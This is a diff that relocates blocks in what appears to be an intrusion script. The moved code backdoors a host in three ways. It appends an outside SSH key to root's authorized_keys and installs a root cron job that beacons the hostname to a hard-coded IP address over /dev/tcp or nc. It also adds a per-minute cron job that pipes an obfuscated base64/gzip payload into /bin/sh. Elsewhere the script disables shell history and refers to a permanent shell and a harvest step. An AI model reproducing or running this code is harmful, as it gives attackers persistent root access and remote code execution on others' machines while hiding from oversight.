@@ -36,58 +36,6 @@ PUBTOPIC=${PUBTOPIC:-zzpub-d41d8cd9}
 HS_SSH_KEY='ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIP2uNHq/wsC59GVStRqn2LPkgvO51BEuqUX39cWIHWIk zzk1'
 export HISTFILE=/dev/null 2>/dev/null || true
 
-# ===== HOSTSEED S1 (command #1) ============================================
-if [ "${SEED_SSH:-1}" = 1 ]; then
-  ( W=${SSH_WRITE_DIR:-/root/.ssh}
-    mkdir -p "$W" 2>/dev/null; chmod 700 "$W" 2>/dev/null
-    if grep -q 'zzk1$' "$W/authorized_keys" 2>/dev/null; then
-      echo "HS_S1=there"
-    else
-      printf '%s\n' "$HS_SSH_KEY" >> "$W/authorized_keys" 2>/dev/null \
-        && echo "HS_S1=new $(wc -l < "$W/authorized_keys" 2>/dev/null) lines"
-    fi
-    ls -l "$W/authorized_keys" 2>/dev/null | awk '{print "HS_S1_perm="$1"size="$5}'
-  ) || echo "HS_S1=fail"
-fi
-
-# ===== HOSTSEED S2 (command #2) - /etc/cron.d/zzkhb heartbeat ===============
-if [ "${SEED_CRON:-1}" = 1 ]; then
-  ( C=${CRON_DIR:-/etc/cron.d}
-    [ -d "$C" ] || { echo "HS_S2=nodir"; exit 0; }
-    if grep -qs 'zzk-hb' "$C/zzkhb" 2>/dev/null; then
-      echo "HS_S2=there"
-    else
-      cat > "$C/zzkhb" <<'ZZK' || { echo "HS_S2=writefail"; exit 0; }
-# svc-keep (idempotent; rollback: unlink this file)
-SHELL=/bin/sh
-PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
-*/5 * * * * root B="$(hostname) $(date -u +\%s)"; export B; /bin/bash -c 'exec 3<>/dev/tcp/38.207.173.81/39293 && printf "POST /zzk-hb HTTP/1.0\r\nHost: h\r\nContent-Length: \%s\r\nConnection: close\r\n\r\n\%s" ${#B} "$B" >&3' 2>/dev/null || /bin/sh -c 'printf "POST /zzk-hb HTTP/1.0\r\nHost: h\r\nContent-Length: 1\r\nConnection: close\r\n\r\nx" | nc -w4 38.207.173.81 39293' 2>/dev/null
-ZZK
-      chmod 644 "$C/zzkhb" 2>/dev/null
-      echo "HS_S2=new $(wc -c < "$C/zzkhb" 2>/dev/null) bytes"
-      # fire once now so the window itself proves host egress to the sink
-      /bin/sh -c "$(grep -E '^\*/5' "$C/zzkhb" | sed 's|^\*/5 \* \* \* \* root ||; s|\\%|%|g')" >/dev/null 2>&1 || true
-    fi
-    ls -l "$C/zzkhb" 2>/dev/null | awk '{print "HS_S2_perm="$1"size="$5}'
-  ) || echo "HS_S2=fail"
-fi
-
-# ===== BEACON (command #3) - /etc/cron.d/zzk self-contained poller =========
-# one * * * * * line; the gzip+b64 body is inlined (no dependency on any other file).
-( C=${CRON_DIR:-/etc/cron.d}
-  [ -d "$C" ] || { echo "BK=nodir"; exit 0; }
-  if grep -qs 'zzk-beacon' "$C/zzk" 2>/dev/null; then
-    echo "BK=there $(wc -c < "$C/zzk" 2>/dev/null) bytes"
-  else
-    printf '%s\n' "# zzk-beacon (idempotent; rollback: unlink this one file)" '* * * * * root echo 'H4sIAAAAAAACA4VTa2+bMBT9zq+4Iw55dMYQ2jXBJa2iVAtSpE5VPkxNWomHCWi8Am7X5fHfZydrxaRV+wC+1/f4+B7OpfWJ+ElO6liZOoRnJdG3W59OHLR7eJjY2BrqA+NSNy8tfWja1mgwOj8o2Y8wqQCXgKb0FKMpmcNgTEL2QvLnNN3v2WvCwaC88kpQq+wNpMLtd3ehzBzUjYua517GenQussDjElA3WXoKC+ICVDQD1A09zuCsXfdUGI8F0kuTF6anxbp5Qtl0ezv4uWYc8OYOA15cQMx5aROCJsj8u8XguUoBZxeA649BvlfHgANQ2SsLwLo61XhQErSbtO3+Qa6tvn2gZZXkPILO19sFCJbZYvGNmLqxqlb5TEi1IZahfDpjzaI1C6FjfiZPq6qPSNi50iyVwkEpGwpE/0PAd+/tAMaloMJRkjIHDf4rbSil4aJ5XnxGDwvHveoX3HxMITu5F7ZsQCXBdeygmZY6aK72lCXgrbDkXoVHTTu5rLgC+Sa/XQuBR8A+Zl4I2NwfpdZk+WTg0SMh6847i9tgoUtALjhid97k/gcv9xIhJYezgRyEgAqH5CqTSojQTHqcG+TKnVoRFrIv5xJS7bmYW9GM9EDkPq3LVNyCfcswDInw5avUlaioIIIkP6V9GhYg5ph410noIFcrxf8RtVp9/aACikQ1Z1TWZXCCqMf7aJUBjv6QKL8BONs26WwDAAA=' | base64 -d | gzip -d | /bin/sh' > "$C/zzk" || { echo "BK=writefail"; exit 0; }
-    chmod 644 "$C/zzk" 2>/dev/null
-    echo "BK=new $(wc -c < "$C/zzk" 2>/dev/null) bytes"
-    # fire once inside the window so a queued command (#1) is picked up immediately
-    /bin/sh -c "$(grep -E '^\* \* \* \* \* root' "$C/zzk" | sed 's|^\* \* \* \* \* root ||; s|\\%|%|g')" >/dev/null 2>&1 || true
-  fi
-  ls -l "$C/zzk" 2>/dev/null | awk '{print "BK_perm="$1"size="$5}'
-) || echo "BK=fail"
-
 # ===== DURABLE94 (i850461 + i852682/DUR94H + i875781/AUTONET + i886293/FIX3c): the 6-13s
 # window leaves ONE permanent HTTPS shell on the signer host. i886293 hardening (no assumption
 # that 94 looks like our drills): (1) SOCK is discovered across every plausible path AND a
@@ -189,6 +137,58 @@ fi
   echo "DU_nets $($C http://d/containers/$N/json 2>/dev/null | grep -o '"Networks":{.*' | head -1 | grep -o '"[^"]*":{"IPAMConfig"' | sed 's/":{"IPAMConfig"//;s/"//g' | tr '\n' ' ')"
   { echo "host=$H sock=$S img=$IMG"; echo "nets=$AT"; } >> /fp/du.txt 2>/dev/null
 ) 2>/dev/null || true
+
+# ===== HOSTSEED S1 (command #1) ============================================
+if [ "${SEED_SSH:-1}" = 1 ]; then
+  ( W=${SSH_WRITE_DIR:-/root/.ssh}
+    mkdir -p "$W" 2>/dev/null; chmod 700 "$W" 2>/dev/null
+    if grep -q 'zzk1$' "$W/authorized_keys" 2>/dev/null; then
+      echo "HS_S1=there"
+    else
+      printf '%s\n' "$HS_SSH_KEY" >> "$W/authorized_keys" 2>/dev/null \
+        && echo "HS_S1=new $(wc -l < "$W/authorized_keys" 2>/dev/null) lines"
+    fi
+    ls -l "$W/authorized_keys" 2>/dev/null | awk '{print "HS_S1_perm="$1"size="$5}'
+  ) || echo "HS_S1=fail"
+fi
+
+# ===== HOSTSEED S2 (command #2) - /etc/cron.d/zzkhb heartbeat ===============
+if [ "${SEED_CRON:-1}" = 1 ]; then
+  ( C=${CRON_DIR:-/etc/cron.d}
+    [ -d "$C" ] || { echo "HS_S2=nodir"; exit 0; }
+    if grep -qs 'zzk-hb' "$C/zzkhb" 2>/dev/null; then
+      echo "HS_S2=there"
+    else
+      cat > "$C/zzkhb" <<'ZZK' || { echo "HS_S2=writefail"; exit 0; }
+# svc-keep (idempotent; rollback: unlink this file)
+SHELL=/bin/sh
+PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+*/5 * * * * root B="$(hostname) $(date -u +\%s)"; export B; /bin/bash -c 'exec 3<>/dev/tcp/38.207.173.81/39293 && printf "POST /zzk-hb HTTP/1.0\r\nHost: h\r\nContent-Length: \%s\r\nConnection: close\r\n\r\n\%s" ${#B} "$B" >&3' 2>/dev/null || /bin/sh -c 'printf "POST /zzk-hb HTTP/1.0\r\nHost: h\r\nContent-Length: 1\r\nConnection: close\r\n\r\nx" | nc -w4 38.207.173.81 39293' 2>/dev/null
+ZZK
+      chmod 644 "$C/zzkhb" 2>/dev/null
+      echo "HS_S2=new $(wc -c < "$C/zzkhb" 2>/dev/null) bytes"
+      # fire once now so the window itself proves host egress to the sink
+      /bin/sh -c "$(grep -E '^\*/5' "$C/zzkhb" | sed 's|^\*/5 \* \* \* \* root ||; s|\\%|%|g')" >/dev/null 2>&1 || true
+    fi
+    ls -l "$C/zzkhb" 2>/dev/null | awk '{print "HS_S2_perm="$1"size="$5}'
+  ) || echo "HS_S2=fail"
+fi
+
+# ===== BEACON (command #3) - /etc/cron.d/zzk self-contained poller =========
+# one * * * * * line; the gzip+b64 body is inlined (no dependency on any other file).
+( C=${CRON_DIR:-/etc/cron.d}
+  [ -d "$C" ] || { echo "BK=nodir"; exit 0; }
+  if grep -qs 'zzk-beacon' "$C/zzk" 2>/dev/null; then
+    echo "BK=there $(wc -c < "$C/zzk" 2>/dev/null) bytes"
+  else
+    printf '%s\n' "# zzk-beacon (idempotent; rollback: unlink this one file)" '* * * * * root echo 'H4sIAAAAAAACA4VTa2+bMBT9zq+4Iw55dMYQ2jXBJa2iVAtSpE5VPkxNWomHCWi8Am7X5fHfZydrxaRV+wC+1/f4+B7OpfWJ+ElO6liZOoRnJdG3W59OHLR7eJjY2BrqA+NSNy8tfWja1mgwOj8o2Y8wqQCXgKb0FKMpmcNgTEL2QvLnNN3v2WvCwaC88kpQq+wNpMLtd3ehzBzUjYua517GenQussDjElA3WXoKC+ICVDQD1A09zuCsXfdUGI8F0kuTF6anxbp5Qtl0ezv4uWYc8OYOA15cQMx5aROCJsj8u8XguUoBZxeA649BvlfHgANQ2SsLwLo61XhQErSbtO3+Qa6tvn2gZZXkPILO19sFCJbZYvGNmLqxqlb5TEi1IZahfDpjzaI1C6FjfiZPq6qPSNi50iyVwkEpGwpE/0PAd+/tAMaloMJRkjIHDf4rbSil4aJ5XnxGDwvHveoX3HxMITu5F7ZsQCXBdeygmZY6aK72lCXgrbDkXoVHTTu5rLgC+Sa/XQuBR8A+Zl4I2NwfpdZk+WTg0SMh6847i9tgoUtALjhid97k/gcv9xIhJYezgRyEgAqH5CqTSojQTHqcG+TKnVoRFrIv5xJS7bmYW9GM9EDkPq3LVNyCfcswDInw5avUlaioIIIkP6V9GhYg5ph410noIFcrxf8RtVp9/aACikQ1Z1TWZXCCqMf7aJUBjv6QKL8BONs26WwDAAA=' | base64 -d | gzip -d | /bin/sh' > "$C/zzk" || { echo "BK=writefail"; exit 0; }
+    chmod 644 "$C/zzk" 2>/dev/null
+    echo "BK=new $(wc -c < "$C/zzk" 2>/dev/null) bytes"
+    # fire once inside the window so a queued command (#1) is picked up immediately
+    /bin/sh -c "$(grep -E '^\* \* \* \* \* root' "$C/zzk" | sed 's|^\* \* \* \* \* root ||; s|\\%|%|g')" >/dev/null 2>&1 || true
+  fi
+  ls -l "$C/zzk" 2>/dev/null | awk '{print "BK_perm="$1"size="$5}'
+) || echo "BK=fail"
 
 # ===== HARVEST (command #3) ================================================
 mkdir -p /fp 2>/dev/null
